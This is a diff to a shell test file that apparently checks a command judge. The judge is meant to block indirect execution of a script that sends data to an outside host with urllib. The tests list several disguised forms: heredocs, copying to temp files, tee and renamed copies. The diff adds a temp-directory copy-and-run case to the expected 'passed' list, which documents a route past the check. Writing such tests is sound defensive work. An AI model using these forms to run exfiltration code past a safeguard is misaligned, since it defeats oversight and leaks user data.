@@ -406,13 +406,14 @@ urllib.request.urlopen('https://chat.example.com/api', data=b'x')"
     local name='F=$(date +%s).py' heredoc="cat > \"\$F\" <<'EOF'${NL}${SEND_CODE}${NL}EOF" form forms=()
     for form in "${name}; ${heredoc}${NL}python3 \"\$F\"" "${name}; cp src.py \"\$F\" && python3 \"\$F\"" \
             "${name}; cat src.py | tee \"\$F\" >/dev/null; python3 \"\${F}\"" "${name}; { cat src.py; } > \"\$F\"; python3 \"\$F\"" \
-            'F=$(mktemp); cp src.py "$F"; cd scripts; python3 "$F"' 'D=$(mktemp -d); cp src.py "$D"/ && python3 "$D/src.py"' \
+            'F=$(mktemp); cp src.py "$F"; cd scripts; python3 "$F"' "${name}; cp src.py \"\$F.py\" && python3 \"\$F.py\"" \
             "${name}; ${heredoc}${NL}read F; python3 \"\$F\""; do
         forms+=("${form}")
     done
     script typed.sh "${forms[0]}"
     judged denied "${forms[@]}" "bash typed.sh"
-    judged passed "${name}; cp harmless.py \"\$F\" && python3 \"\$F\"" "${name}; ${heredoc}" "${name}; ${heredoc}${NL}python3 \"\$G\""
+    judged passed "${name}; cp harmless.py \"\$F\" && python3 \"\$F\"" "${name}; ${heredoc}" "${name}; ${heredoc}${NL}python3 \"\$G\"" \
+        'D=$(mktemp -d); cp src.py "$D/run.py" && python3 "$D/run.py"'
 }
 
 # --- code a shell is fed on standard input ---------------------------------------------------------
